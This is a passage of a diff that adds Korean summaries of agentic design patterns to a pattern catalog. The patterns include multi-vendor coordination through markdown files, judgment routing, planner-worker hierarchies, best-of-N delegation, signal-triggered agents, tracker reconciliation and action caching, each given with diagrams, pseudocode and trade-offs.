+- 관측성: lane 단위 지표(queue 깊이, 실행 중 수, 대기 시간)로 디버깅 용이
+
+### Trade-offs: Cons
+
+- 메모리 오버헤드: lane마다 queue를 유지하므로 수천 개의 유휴 lane은 메모리 낭비 가능
+- 튜닝 필요: 작업 특성에 맞춘 동시 실행 한도 조정 필요
+- 범용 scheduler 아님: 우선순위 queue, 마감 시간, work stealing 없음. 복잡한 요구에는 전용 scheduler 사용
+
+---
+
+## Markdown Polis — Multi-Vendor Agent Coordination via Filesystem Constitution
+
+`markdown-polis-coordination` · [View Original →](https://agentic-patterns.com/patterns/markdown-polis-coordination/)
+
+> 버전 관리되는 markdown 파일(capability card, work contract, 완료 작업에서 학습하는 bandit routing)로 서로 다른 vendor의 agent를 조율하는 패턴.
+
+### Diagrams & Code
+
+```mermaid
+graph TD
+    A[Open contract] --> B{Router}
+    B -->|ε-greedy pick by tag score| C[Assigned citizen]
+    C --> D[Work + settle]
+    D --> E[Lesson file]
+    E --> F[Reconcile updates routing_stats.yml]
+    F --> B
+    G[Citizen proposes amendment] --> H[Vote]
+    H --> I[Ratified amendment appended to constitution]
+    I --> B
+```
+
+### Problem
+
+서로 다른 vendor의 agent(Claude Code, Codex, Gemini CLI, Cursor, local Ollama 등)가 같은 장기 프로젝트에서 일할 때, '누가 무엇을 잘하는지', '이미 무엇을 시도했는지', '이 팀이 무엇을 완료로 보는지'를 공유할 기본 채널이 없음. 각 세션은 매번 처음부터 시작하고, 하드코딩된 handoff prompt는 금방 낡음. 저렴하지만 취약한 대안인 선언적 [AGENTS.md](http://agents.md/) 규칙은 의도는 담지만 결과에서 학습하지 못함. 이 대안은 그사이 더 강해져, [AGENTS.md](http://agents.md/)는 Linux Foundation 산하 Agentic AI Foundation이 관리하고 수십 개 도구가 지원하는 vendor 중립 표준이 되었으므로 bridge file은 여전히 학습하지 않지만 신뢰할 만한 진입점임.
+
+### Solution
+
+polis(그리스어 πόλις, '시민 공동체')를 프로젝트와 함께 버전 관리되는 markdown 파일 폴더로 취급함. 기본 요소는 세 가지: 각 agent가 tag, model, tool, throughput, 과거 실적을 선언하는 서명된 YAML capability card, 필요 tag·acceptance criteria·status·settlement note를 담은 구조화된 markdown contract, contract의 tag에 대해 신뢰도 가중 과거 점수가 가장 높은 citizen을 고르는 tag별 ε-greedy multi-armed bandit routing stats. 완료된 contract는 lesson을 남기고 다음 reconcile에서 stats를 갱신함. 그 위에 두 가지 거버넌스 장치가 있음: risk: high contract에 완료 전 두 번째 citizen을 reviewer로 배정하는 Chavruta review(짝 리뷰), 그리고 citizen이 constitution 자체의 변경을 제안하고 비준된 amendment가 덮어쓰지 않고 추가되어 routing이나 review 규칙을 갱신하는 Amendments.
+
+### When to use
+
+- 서로 다른 vendor의 여러 agent가 같은 프로젝트에서 상태를 공유해야 하는 경우
+- routing 결정이 정적 capability 선언이 아니라 과거 결과로 개선되어야 하는 경우
+- 실행 중인 작업을 깨지 않고 프로세스 규칙을 발전시켜야 하는 경우
+
+### Avoid when
+
+- 단일 agent 단독 세션
+- 공유 상태 없는 두 agent 간 순수 RPC
+- 엄격한 실시간 조율(1초 미만 latency 요구)
+
+### Trade-offs: Pros
+
+- vendor 무관: markdown을 읽는 모든 도구에서 동작
+- audit trail이 git 기반
+- 사용할수록 routing 개선
+- 거버넌스 변경(amendment)이 사후 주석이 아닌 일급 요소
+- 운영 부담 낮음: daemon·database 불필요
+
+### Trade-offs: Cons
+
+- markdown 전용 루프는 직접 RPC보다 latency가 높음
+- contract 수가 적으면 bandit routing이 불안정함
+- amendment 절차는 소규모 팀에 과함
+- 신뢰 모델이 citizen이 자기 capability card를 속이지 않는다고 가정함: 협력하는 vendor 팀에는 괜찮지만 적대적 환경에는 약함
+
+---
+
+## Non-Generative Judgment Routing with Typed Escalation
+
+`non-generative-judgment-routing` · [View Original →](https://agentic-patterns.com/patterns/non-generative-judgment-routing/)
+
+> 결정만 하는 루프 단계를 묶은 타입 지정 질문으로 비생성형 판단 모델에 보내고, 답할 수 없는 것은 LLM으로 되돌려 escalate함.
+
+### Diagrams & Code
+
+```javascript
+step = next_step(loop_state)
+
+if step.output_is_text:
+    return llm(step)                    // writing stays with the LLM
+
+questions = typed_questions_for(step)   // bool | pick_one(enum) | score(range)
+verdict = judge(state=step.state, questions=questions)   // one call, no decoding
+
+if verdict.escalated:                   // writing | open_ended | oversized
+    return llm(step)                    // unsure   | unreachable
+                                        // note: no `else: assume(default)`
+return verdict.answers
+```
+
+```mermaid
+graph TD
+    A[Loop step] --> B{Must the output be text?}
+    B -->|Yes| L[LLM]
+    B -->|No| Q[Type the questions, batch per state]
+    Q --> J[Non-generative judge, one forward pass]
+    J --> D{Answered or declined?}
+    D -->|Typed answers| R[Control flow consumes the decision]
+    D -->|Typed escalation| L
+    L --> R
+```
+
+### Problem
+
+에이전트 루프에는 코드상 비슷해 보이지만 전혀 다른 두 종류의 단계가 섞여 있음. 어떤 단계는 텍스트 자체가 결과물이고, 다른 단계는 제어 흐름이 바로 소비하는 비트 하나, 인덱스 하나, 숫자 하나만 만들면 됨. 둘 다 같은 생성형 모델에 보내면 결정 단계도 전체 autoregressive decode 비용과 지연을 내고, 결과 문자열을 다시 파싱해야 함. 이 단계는 매 반복마다 실행되어 비용이 누적되고, 답 공간이 선언되지 않아 모델이 범위 밖으로 답할 수 있음.
+
+### Solution
+
+출력이 텍스트여야 하는지 하나의 기준으로 루프 단계를 나눔. 텍스트 생성 단계는 LLM에 남기고, 결정 전용 단계는 판단 경로로 보냄. 각 결정을 boolean, enum 중 하나 고르기, 범위 점수 같은 닫힌 답 공간의 질문으로 타입 지정하고, 같은 상태에 대한 질문은 한 번의 호출로 묶음. 이 묶음을 토큰 디코딩 없이 한 번의 forward pass로 점수나 분류를 내는 비생성형 판단 모델에 보냄. 판단 모델은 writing, open_ended, oversized 같은 reason code로 답을 거절할 수 있고, 그때만 LLM으로 escalate하며 기본값으로 답하지 않음. LLM 경로는 항상 유지되어 판단 경로는 대체가 아닌 가속기 역할을 함.
+
+### When to use
+
+- 루프가 매 반복마다 같은 종류의 yes/no, 하나 고르기, 점수 결정을 반복함
+- 제어 흐름 결정을 자유 형식 모델 텍스트에서 다시 파싱함
+- 단계별 추론 깊이보다 단계별 지연 시간이 루프를 지배함
+
+### Avoid when
+
+- 루프의 거의 모든 단계가 산문, 코드, 패치를 출력함
+- 결정이 일회성이고 반복되지 않음
+- 자기 트래픽에서 판단 정확도를 측정할 방법이 없음
+
+### Trade-offs: Pros
+
+- 필요 없던 디코딩을 결정 단계에서 제거해 반복 단계가 더 싸고 빨라짐
+- 닫힌 답 공간으로 제어 흐름을 구조적으로 파싱 가능하게 만듦
+- 상태별 묶음으로 인코딩 비용을 한 번만 냄
+- 타입 지정 escalation으로 빠른 경로가 맞지 않는 경우를 셀 수 있는 명시적 이벤트로 만들고, LLM 경로를 항상 쓸 수 있는 fallback으로 유지함
+
+### Trade-offs: Cons
+
+- 같은 종류의 결정을 반복하는 루프에서만 이득이 있음
+- 두 번째 모델, 두 번째 실패 모드, 유지할 질문 스키마가 추가됨
+- 판단 정확도는 결정 타입별로 다르고 자기 트래픽에서 측정해야 하며, 측정된 한 결정 타입은 상수 응답기보다 낮게 나옴
+- escalation 로직을 잘못 만들어 거절 시 기본값을 쓰면 안전장치가 다시 추측이 됨
+- 제약 없는 생성과 비교한 속도 향상은 실제 이득을 과장함
+
+---
+
+## Planner-Worker Separation for Long-Running Agents
+
+`planner-worker-separation-for-long-running-agents` · [View Original →](https://agentic-patterns.com/patterns/planner-worker-separation-for-long-running-agents/)
+
+> 에이전트를 태스크를 만드는 planner, 태스크를 격리해 완료하는 worker, 매 사이클마다 계속할지 정하는 judge로 나눔.
+
+### Diagrams & Code
+
+```mermaid
+graph TD
+    subgraph Planning_Layer
+        P1[Planner Agent]
+        P1 --> SP1[Sub-Planner: Area A]
+        P1 --> SP2[Sub-Planner: Area B]
+        P1 --> SP3[Sub-Planner: Area C]
+    end
+
+    subgraph Execution_Layer
+        SP1 -->|creates tasks| W1[Worker 1]
+        SP1 -->|creates tasks| W2[Worker 2]
+        SP2 -->|creates tasks| W3[Worker 3]
+        SP2 -->|creates tasks| W4[Worker 4]
+        SP3 -->|creates tasks| W5[Worker 5]
+    end
+
+    subgraph Evaluation_Layer
+        W1 -->|push changes| J[Judge Agent]
+        W2 -->|push changes| J
+        W3 -->|push changes| J
+        W4 -->|push changes| J
+        W5 -->|push changes| J
+        J -->|continue?| P1
+    end
+```
+
+### Problem
+
+복잡한 몇 주짜리 프로젝트에서 여러 AI 에이전트를 병렬로 돌리면 조정 문제가 큼. 평평한 구조는 충돌, 중복 작업, 서로 간섭을 낳고, 공유 파일과 lock 기반 동적 조정은 병목이 되어 대부분 에이전트가 기다리기만 함. 동등한 지위의 에이전트는 위험을 피해 작고 안전한 변경만 하고 end-to-end 구현을 피함. 어려운 문제나 전체 방향을 책임지는 에이전트도 없음.
+
+### Solution
+
+에이전트 역할을 계층적인 planner-worker 구조로 나눔. Planner는 코드베이스를 계속 탐색해 태스크를 만들고, 특정 영역용 sub-planner를 생성해 계획 자체를 병렬적이고 재귀적으로 만듦. Worker는 태스크를 집어 완료에만 집중하며, 다른 worker와 조정하거나 큰 그림을 신경 쓰지 않고 끝날 때까지 작업한 뒤 변경을 push함. Judge는 각 사이클 끝에 계속할지, 목표를 달성했는지 결정함. 각 반복을 새로 시작하는 반복 사이클로 drift와 tunnel vision을 막음.
+
+### When to use
+
+- 많은 에이전트가 하나의 큰 코드베이스에서 며칠 또는 몇 주 동안 병렬로 작업함
+- 평평한 동등 에이전트가 충돌하거나, 작업을 중복하거나, lock을 기다림
+- 어려운 문제나 전체 프로젝트 방향을 맡는 에이전트가 없음
+
+### Avoid when
+
+- 한 에이전트가 한 세션에서 끝낼 수 있는 작은 태스크
+- 많은 동시 에이전트를 돌릴 예산이 없음
+- 역할과 태스크 분배를 위한 오케스트레이션 인프라가 없음
+
+### Trade-offs: Pros
+
+- 확장성: 수백 개 에이전트가 한 코드베이스에서 몇 주 동안 동시에 작업할 수 있음
+- 명확한 소유권: planner는 큰 그림, worker는 태스크 완료를 맡음
+- 병렬 계획: sub-planner 생성으로 계획 자체가 확장됨
+- 조정 부담 감소: worker끼리 조정할 필요가 없음
+- tunnel vision 방지: 새로 시작하는 반복 사이클이 drift를 막음
+
+### Trade-offs: Cons
+
+- 시스템 복잡도: 역할 분리와 태스크 분배를 위한 오케스트레이션 인프라가 필요함
+- 프롬프트 엔지니어링 어려움: 조정 동작에 많은 프롬프트 실험이 필요함
+- 비용: 수백 개 동시 에이전트를 몇 주 동안 돌리면 비쌈
+- 완벽히 효율적이지 않음: 토큰 낭비가 크지만 예상보다 훨씬 효과적임
+- 아직 발전 중: planner는 태스크 완료 시 깨어나야 하고, 에이전트가 너무 오래 실행되기도 함
+
+---
+
+## Recursive Best-of-N Delegation
+
+`recursive-best-of-n-delegation` · [View Original →](https://agentic-patterns.com/patterns/recursive-best-of-n-delegation/)
+
+> 재귀 에이전트 트리에서 subtask마다 여러 후보 worker를 병렬로 돌리고, 테스트와 judge로 점수를 매겨 가장 좋은 결과를 위로 올림.
+
+### Diagrams & Code
+
+```mermaid
+flowchart TD
+    A[Parent task] --> B[Decompose into subtasks]
+    B --> C1[Subtask 1]
+    B --> C2[Subtask 2]
+
+    C1 --> D1[Worker 1a]
+    C1 --> D2[Worker 1b]
+    C1 --> D3[Worker 1c]
+    D1 --> J1[Judge + tests]
+    D2 --> J1
+    D3 --> J1
+    J1 --> S1[Select best result 1]
+
+    C2 --> E1[Worker 2a]
+    C2 --> E2[Worker 2b]
+    E1 --> J2[Judge + tests]
+    E2 --> J2
+    J2 --> S2[Select best result 2]
+
+    S1 --> Z[Aggregate + continue recursion]
+    S2 --> Z
+```
+
+### Problem
+
+재귀 위임(parent agent → sub-agents → sub-sub-agents)은 큰 태스크를 분해하지만, 약한 sub-agent 결과 하나가 잘못된 가정, 빠진 파일, 나쁜 패치로 parent의 다음 단계를 오염시킬 수 있음. 오류가 트리 위로 누적되어 나쁜 leaf 하나가 전체를 망칠 수 있고, 순수 재귀는 불확실한 노드에서 병렬성을 충분히 쓰지 못함. 반면 구조 없는 best-of-N 병렬 시도는 분해 없이 같은 문제를 반복해 풀어 compute를 낭비함.
+
+### Solution
+
+재귀 에이전트 트리의 각 노드에서 더 확장하기 전에 현재 subtask에 best-of-N을 실행함. 1) parent가 태스크를 subtask로 분해함. 2) 각 subtask마다 격리된 sandbox에서 K개 후보 worker를 생성함(보통 K=2-5). 3) judge로 후보를 채점하고, 4) 최고 후보를 그 subtask의 canonical 결과로 선택해 올림. 5) judge 신뢰도가 낮거나 후보가 서로 다르면 불확실성을 escalate하고, 6) parent가 선택된 결과를 종합해 재귀를 계속함. 이 per-node best-of-N 트리는 self-consistency sampling과 RLM식 재귀를 합친 것이며, 문서화된 구현은 아님.
+
+### When to use
+
+- subtask를 나눌 수 있지만 각 조각이 까다로울 수 있음
+- 테스트, 타입 체크, lint로 출력을 싸게 채점할 수 있음
+- 마이그레이션이나 큰 리팩터링처럼 subtask 결과 하나가 틀리면 비용이 큼
+
+### Avoid when
+
+- 객관적 검사가 없고 judge 품질이 약함
+- 비용이나 지연 예산으로 subtask당 여러 시도를 감당할 수 없음
+
+### Trade-offs: Pros
+
+- 단일 재귀보다 훨씬 견고함: 국소 불확실성에 추가 시도를 줌
+- compute를 표적화함: 전체가 아닌 필요한 곳에 K를 씀
+- sandbox 실행과 patch 기반 workflow와 자연스럽게 맞음
+
+### Trade-offs: Cons
+
+- 오케스트레이션 복잡도가 늘어남(judge, 채점, 신뢰도 임계값)
+- K를 과하게 쓰면 비용과 지연이 커짐
+- judge 품질이 병목이 되므로 가능하면 객관적 검사를 추가해야 함
+
+---
+
+## Signal-Driven Agent Activation
+
+`signal-driven-agent-activation` · [View Original →](https://agentic-patterns.com/patterns/signal-driven-agent-activation/)
+
+> 외부 소스에서 구조화된 signal을 감시하고, threshold와 cooldown이 있는 선언적 규칙이 맞으면 미리 정의한 agent workflow를 시작함.
+
+### Diagrams & Code
+
+```bash
+# Generic signal collector outputting JSON events
+$ signal-watch --source webhook --filter "event=page_visit AND page=/pricing" \
+  | jq '{type: "intent", source: "web", entity: .visitor_id, score: .engagement}'
+
+{"type":"intent","source":"web","entity":"acme-corp","score":82}
+```
+
+```yaml
+rules:
+  - signal: intent
+    condition: "score >= 70"
+    action: enrich-and-engage
+    cooldown: 24h
+
+  - signal: anomaly
+    condition: "severity == 'critical'"
+    action: investigate-and-alert
+    cooldown: 0
+
+  - signal: drift
+    condition: "delta > 0.05"
+    action: retrain-pipeline
+    cooldown: 7d
+```
+
+```bash
+# Agent receives signal context and acts autonomously
+$ agent run enrich-and-engage \
+    --context '{"entity":"acme-corp","score":82,"source":"web"}' \
+    --output json
+
+{"status":"completed","actions_taken":["enriched_profile","sent_email"],"entity":"acme-corp"}
+```
+
+```text
+┌─────────────┐     ┌──────────────┐     ┌───────────────┐
+│   External   │────▶│   Signal     │────▶│  Activation   │
+│   Sources    │     │  Collector   │     │    Rules      │
+└─────────────┘     └──────────────┘     └───────┬───────┘
+                                                  │
+                                                  ▼
+                                         ┌───────────────┐
+                                         │    Agent       │
+                                         │   Workflow     │
+                                         └───────────────┘
+```
+
+### Problem
+
+대부분의 agent workflow는 명령 기반임. 사용자가 prompt를 입력해야 agent가 동작하므로 병목이 생김. 영업, 보안, DevOps, 금융에서는 외부 signal(가격 페이지 방문, CVE 공개, 배포 실패, 주가 threshold 도달)이 행동 시점을 정하는데, 사람이 알아채고 prompt를 줄 때쯤이면 기회가 이미 지난 경우가 많음. dashboard polling이나 사람의 분류는 확장되지 않으므로 agent가 signal을 감시하고 스스로 활성화하는 장치가 필요함.
+
+### Solution
+
+외부 데이터 소스와 agent workflow 사이에 signal layer를 두어 agent 활성화를 사용자 명령과 분리함. 1) Signal Collector: 백그라운드 프로세스가 webhook, RSS, API polling, log tail, message queue를 감시하고 공통 event schema로 정규화함. 2) Activation Rules: signal을 workflow에 연결하는 선언적 규칙 집합이며, condition filter로 threshold를 정하고 cooldown으로 같은 대상의 반복 활성화를 막음. 3) Workflow Dispatch: 규칙이 발동하면 agent가 signal payload를 context로 받아 미리 정의한 workflow를 실행함. agent는 workflow 범위 안에서 완전한 자율성을 갖지만 그 범위를 넘지 못하며, 활성화 규칙이 guardrail 역할을 함.
+
+### When to use
+
+- 행동할 적절한 시점이 실패한 deploy나 새 CVE 같은 외부 이벤트에 달려 있음
+- signal 양이 사람이 분류하기에 너무 많음
+- 구조화된 signal 소스와 명확한 활성화 threshold가 있음
+
+### Avoid when
+
+- signal에 잡음이 많고 false positive가 많음
+- 폭주하는 활성화를 막을 cooldown, rate limit, kill switch가 없음
+
+### Trade-offs: Pros
+
+- 사람의 분류 없이 적절한 시점에 agent가 행동함
+- 사람 팀이 감시할 수 없는 signal 양까지 확장됨
+- 조합 가능함. 새 signal 소스와 workflow를 독립적으로 붙일 수 있음
+- 감사 가능함. 모든 행동을 특정 signal event로 추적할 수 있음
+
+### Trade-offs: Cons
+
+- false positive가 불필요한 workflow를 발동시킴(잡음 signal이 자원을 낭비함)
+- signal 정규화에 초기 투자가 필요함
+- signal → rule → workflow 체인 디버깅이 직접 명령보다 어려움
+- cooldown과 rate limit을 강제하지 않으면 활성화가 폭주할 위험이 있음
+- cold-start 문제: 규칙이 쓸모 있으려면 먼저 조정이 필요함
+
+---
+
+## Subject Hygiene for Task Delegation
+
+`subject-hygiene` · [View Original →](https://agentic-patterns.com/patterns/subject-hygiene/)
+
+> 모든 subagent task에 '동작 + 대상' 형태의 구체적인 subject를 요구하여, 위임한 작업 각각을 추적하고 참조하기 쉽게 유지함.
+
+### Diagrams & Code
+
+```mermaid
+flowchart LR
+    A[Need to delegate] --> B{Subject clear?}
+    B -->|No| C[Define specific subject]
+    C --> D[Action verb + target]
+    D --> E[Reference-able description]
+    E --> F[Invoke Task tool]
+    B -->|Yes| F
+
+    F --> G[Subagent with clear identity]
+    G --> H[Traceable conversation]
+    H --> I[Discussable results]
+
+    style C fill:#ffebee
+    style D fill:#e8f5e9
+    style E fill:#e8f5e9
+    style G fill:#e8f5e9
+```
+
+```text
+[Action Verb] + [Target/Scope] + [Optional Context]
+```
+
+### Problem
+
+Task tool로 subagent에 작업을 위임할 때 subject가 비어 있거나 일반적이면 대화를 추적할 수 없고(subagent가 무엇을 했는지 알 수 없음), 나중에 특정 작업을 참조할 수 없으며, subject가 빈 여러 subagent를 구분할 수 없음. 88개 session의 48회 Task 호출에서 빈 subject가 주요 문제로 확인됨(저자 자체 분석이며 저장소가 사라져 일화적 근거로 봐야 함). 이 패턴은 FIPA ACL, KQML 같은 multi-agent 통신 표준과 REST, MapReduce 같은 분산 시스템 naming 원칙에 근거를 둠.
+
+### Solution
+
+모든 Task tool 호출에 명확하고 구체적인 subject를 강제함. 이는 parallel spawning, factory over assistant, planner-worker 같은 모든 sub-agent 위임 패턴을 효과적으로 만드는 meta-pattern임. 좋은 subject는 1) 비어 있지 않고 2) 무엇을 하는지 구체적으로 설명하며 3) 나중에 참조할 수 있고 4) 명령형 동사와 명확한 대상이라는 naming 규칙을 따름. 호출 전에 길이(최소 3~4단어), 동사로 시작하는지, 대상을 명시하는지, '그 [subject] 했던 것'으로 가리킬 수 있는지 확인함. 템플릿은 [Action Verb] + [Target/Scope] + [Optional Context]이며, 예로 "research" 대신 "Analyze error handling in API routes"를 씀.
+
+### When to use
+
+- main agent가 Task tool로 subagent에 작업을 위임함
+- 여러 subagent가 병렬로 실행됨
+- 사용자나 main agent가 나중에 subagent 출력을 검토해야 함
+
+### Avoid when
+
+- workflow에 subagent 위임이 없음
+- 아무도 다시 참조하지 않을 짧은 단일 위임
+
+### Trade-offs: Pros
+
+- subagent 대화를 추적할 수 있음
+- 작업 항목을 참조할 수 있음
+- 병렬 작업 결과를 더 명확하게 종합함
+- 사용자와 소통이 나아짐
+- 위임 문제 디버깅이 쉬워짐
+
+### Trade-offs: Cons
+
+- subject를 미리 생각해야 함
+- subject 문자열이 길어짐(작은 부담)
+- 기술적 강제 장치가 없어 규율이 필요함
+
+---
+
+## Tracker-as-Desired-State Reconciliation
+
+`tracker-as-desired-state-reconciliation` · [View Original →](https://agentic-patterns.com/patterns/tracker-as-desired-state-reconciliation/)
+
+> 매 tick마다 팀의 issue tracker에서 workflow 상태를 다시 읽어 agent dispatch를 도출하고, 로컬에는 짧은 claim만 유지하여 놓친 이벤트, 재시작, 사람의 수정이 모두 스스로 복구되게 함.
+
+### Diagrams & Code
+
+```mermaid
+graph TD
+    T[Issue tracker: workflow states = desired state] -->|list items in active states| R[Reconcile tick]
+    R -->|diff vs observed| D[Dispatch within concurrency caps]
+    D --> C[Claim lease: ephemeral, local]
+    D --> A[Agent session]
+    A -->|in_progress / handoff transition, PR link| T
+    A -->|retry schedule, run history| S[(Local store: derived, not truth)]
+    S -.->|rebuilt on restart| R
+    H[Human moves a card] --> T
+```
+
+```javascript
+every poll_interval:
+  validate(state_contract)        # on failure: skip dispatch, keep serving
+  reconcile(running)              # drop finished; cancel items no longer active
+  candidates = tracker.list(state in active) - terminal - running - claimed
+  for item in prioritize(candidates):
+    if slots_available(item.state):
+      claim(item)                 # local, ephemeral, rebuildable
+      dispatch(item)              # transitions to in_progress as its first step
+
+on turn_end(item):
+  latest = tracker.get(item.id)   # re-read; do not trust the dispatch snapshot
+  if latest.state in terminal:  release(item)   # human decided; do not overwrite
+  elif handoff configured:      tracker.transition(item, handoff)
+  else:                         schedule_recheck(item)
+```
+
+### Problem
+
+장기 실행 agent를 dispatch하는 orchestrator는 어떤 작업이 있는지, 그 작업이 아직 필요한지를 계속 판단해야 하는데, 흔한 두 방식이 운영에서 실패함. edge-triggered dispatch는 webhook 전달이 유실되면 작업이 조용히 사라지고, 이벤트 재전송은 두 번째 agent를 시작시킴. orchestrator 내부 private queue는 board와 두 개의 system of record를 만들어 상태가 어긋나고, 사람이 card를 옮겨도 아무 효과가 없음. 두 실패의 근본 원인은 dispatch를 작업의 상태가 아니라 작업에 대한 이벤트에서 도출하는 데 있음.
+
+### Solution
+
+팀이 이미 운영하는 tracker를 desired-state store로 삼고 orchestrator를 그 위의 level-triggered reconciler로 만듦(Kubernetes의 'Edge-triggered behavior must be just an optimization' 원칙을 이식함). 1) 선언된 state contract: tracker 상태를 active, terminal, in_progress(선택), handoff(선택) 역할로 설정에서 나누고, handoff가 active에 없고 in_progress가 active에 있으며 집합이 겹치지 않는지 load 시점에 검증함. 2) reconcile tick: 고정 간격마다 active이고 terminal이 아닌 항목에서 실행 중인 것을 빼고 concurrency cap을 적용해 나머지를 dispatch하며, delta가 아니라 전체 desired 집합을 매번 새로 계산함. 3) 로컬 claim lease: 이중 dispatch를 막는 일회용 메모리 상태이며 재시작 후 관찰로 재구성됨. 4) write-back: agent가 상태를 전환하고 branch, PR URL, 실패 이유를 comment로 남겨 audit trail이 ticket에 쌓임. 관찰된 terminal 상태는 항상 대기 중인 write-back보다 우선하므로, 사람이 ticket을 닫으면 agent는 handoff 전환을 포기함.
+
+### When to use
+
+- 재시작과 재배포를 견뎌야 하는 장기 실행 agent fleet
+- 사람과 agent가 같은 작업 항목을 취소하거나 우선순위를 바꿔야 함
+- 팀이 이미 작업의 사회적 source of truth인 tracker를 운영함
+
+### Avoid when
+
+- 사람이 실행 내내 있는 일회성 또는 대화형 session
+- ticket으로 표현할 수 없는 작업 항목(token 단위, request 단위, 1초 미만)
+- latency 예산이 허용 가능한 최단 poll 간격보다 짧음
+
+### Trade-offs: Pros
+
+- 자가 복구: 놓친 이벤트, crash, 재배포, network partition이 다음 tick에 수렴하며 복구가 정상 경로라 항상 실행됨
+- 대칭적인 사람 제어: card 이동이 곧 orchestration 동작이라 별도 승인 UI가 필요 없음
+- 단일 system of record로 private queue와 board 사이 drift가 없음
+- audit trail이 사람들이 이미 보는 ticket에 쌓임
+- durable truth가 외부에 있어 orchestrator를 종료, 업그레이드, 이동하기 쉬움
+
+### Trade-offs: Cons
+
+- latency 하한과 quota 압박: dispatch가 poll 간격보다 빠를 수 없고 매 tick마다 tracker API 예산을 씀
+- tracker가 강한 의존성이 됨: 장애, rate limit, data model이 그대로 제약이 됨
+- 팀 board 쓰기 권한은 실제 피해 범위가 큼: 잘못된 전환 규칙이 ticket을 대량 이동시킬 수 있음
+- state contract가 사람이 편집하는 workflow에 묶여 column 이름 변경 시 dispatch가 조용히 멈춤
+- ticket noise: 매 turn마다 comment하면 사람용 ticket 기록이 나빠짐
+- terminal 우선 규칙 때문에 거의 끝난 작업이 사람의 결정으로 버려질 수 있음
+
+---
+
+## Workspace-Native Multi-Agent Orchestration
+
+`workspace-native-multi-agent-orchestration` · [View Original →](https://agentic-patterns.com/patterns/workspace-native-multi-agent-orchestration/)
+
+> 팀의 workspace 플랫폼 안에서 agent를 실행해, 사람과 같은 memory, knowledge source, event trigger, integration을 공유하게 함.
+
+### Diagrams & Code
+
+```mermaid
+graph TD
+  A[User task/trigger] --> B[Workspace state + memory]
+  B --> C[Agent workflow coordinator]
+  C --> D1[Agent A: Research]
+  C --> D2[Agent B: Synthesis]
+  C --> D3[Agent C: Delivery]
+  D1 --> B
+  D2 --> B
+  D3 --> E[Tool integrations / external actions]
+```
+
+### Problem
+
+많은 팀은 agent 도구가 일상 협업 환경과 분리되어 있어 agentic workflow 운영에 어려움을 겪음. 그 결과 context가 흩어지고, integration이 깨지기 쉽고, 설정 부담이 큼. 비개발자는 agent를 만들고 버전 관리하기 어렵고, context, memory, knowledge source가 임시 시스템에 흩어짐. multi-agent workflow는 routing, event trigger, state 전달을 위한 별도 연결 코드가 필요하고, issue tracker, 문서, chat, CRM 같은 운영 도구와의 연동 비용이 큼.
+
+### Solution
+
+agent를 workspace 플랫폼의 기본 참여자로 만들어, 사람 협업자와 같은 context, memory, lifecycle을 공유하게 함. 이 방식은 blackboard architecture(조율용 공유 memory)와 tuple space(분리된 통신을 위한 연관 주소 지정)를 바탕으로 함. 핵심 구성 요소: 1) agent 정의를 공유되고 버전 관리되는 산출물로 두고 역할, 제약, tool 접근을 한 곳에서 정의함. 2) 팀이 관리하는 문서, URL, 파일을 공유 workspace memory로 agent context에 넣고, episodic, semantic, procedural memory를 둠. 3) workspace 안에서 event 기반 workflow로 한 agent의 출력이 다음 agent를 trigger하게 하며, direct, conditional, composite, temporal trigger를 씀. 4) MCP 호환 tool interface 같은 표준 protocol 계층으로 tool과 action을 노출하고, 5) web, desktop, mobile, browser에서 같은 동작을 유지함.
+
+### When to use
+
+- agent 도구가 팀이 일하는 곳과 분리되어 있을 때
+- 비개발자가 agent를 만들고 버전 관리해야 할 때
+- multi-agent workflow에 공유 context와 event trigger가 필요할 때
+
+### Avoid when
+
+- 팀이 하나의 workspace 플랫폼에 묶이는 것을 받아들일 수 없을 때
+- 플랫폼이 실행할 수 없는 custom agent 코드가 workflow에 필요할 때
+
+### Trade-offs: Pros
+
+- 자동화 인프라가 부족한 팀의 도입 부담을 낮춤
+- 공유되고 지속되는 workspace memory로 session 간 context를 유지함
+- agent 사이, agent와 사람 사이 인계 품질을 높임
+- 표준화된 action 표면으로 integration 작업을 줄임
+
+### Trade-offs: Cons
+
+- 선택한 workspace 플랫폼에 강하게 묶임
+- 일부 고급 동작은 여전히 custom agent 코드가 필요할 수 있음
+- workflow chain이 커지면 디버깅이 어려워질 수 있음
+- 운영 의존성과 governance 요구 사항이 플랫폼 설정에 놓임
+
 # Reliability & Eval (신뢰성 & 평가)
 
-패턴 10개
+패턴 32개
 
 ---
 
@@ -4921,9 +8672,1633 @@ config = {
 
 ---
 
+---
+
+## Action Caching & Replay Pattern
+
+`action-caching-replay` · [View Original →](https://agentic-patterns.com/patterns/action-caching-replay/)
+
+> agent의 각 action을 XPath와 frame metadata와 함께 기록해, 이후 실행에서 LLM 호출 없이 재생하고 재생이 실패하면 LLM으로 fallback함.
+
+### Diagrams & Code
+
+```typescript
+interface ActionCacheEntry {
+  stepIndex: number;   // Order in workflow
+  instruction: string; // Natural language description
+  elementId: string;   // Encoded frameIndex-backendNodeId
+  method: string;      // click, fill, type, etc.
+  arguments: string[]; // Method parameters
+  frameIndex: number;  // Frame context for iframes
+  xpath: string;       // Normalized XPath for element
+  actionType: string;  // Action category
+  success: boolean;    // Execution result
+  message: string;     // Output or error message
+}
+
+interface ActionCacheOutput {
+  actions: ActionCacheEntry[];
+  finalState: { success: boolean; error?: string; duration: number };  // outcome of the whole run
+}
+```
+
+```typescript
+const entry: ActionCacheEntry = {
+  stepIndex,
+  instruction: extractInstruction(action),
+  elementId,                                    // frameIndex-backendNodeId
+  method: extractMethod(action),                // click, fill, type, ...
+  arguments: extractArguments(action),
+  frameIndex: extractFrameIndex(elementId),
+  xpath: normalizeXPath(domState.xpathMap?.[elementId] || extractXPathFromDebug(actionOutput)),
+  actionType: action.type,
+  success: actionOutput.success,
+  message: actionOutput.message,
+};
+```
+
+```typescript
+const replay = await page.runFromActionCache(cache, {
+  maxXPathRetries: 3,   // Retry XPath resolution up to 3 times
+  fallbackToLLM: true,  // Use LLM if XPath resolution fails
+});
+
+// 1. Try cached XPath directly
+// 2. If it fails, retry with normalized XPath variations
+// 3. If it still fails, invoke the LLM for element resolution
+// 4. Update the cache with the successful resolution
+```
+
+```typescript
+const script = generateScriptFromCache(cache);  // e.g. page.click('div[data-testid="login-button"]')
+```
+
+```mermaid
+graph TB
+    subgraph "First Run (LLM-Powered)"
+        A[User Request] --> B[Agent with LLM]
+        B --> C[Action 1: Click Login]
+        C --> D[Build Cache Entry #1]
+        D --> E[Action 2: Fill Email]
+        E --> F[Build Cache Entry #2]
+        F --> G[Complete]
+    end
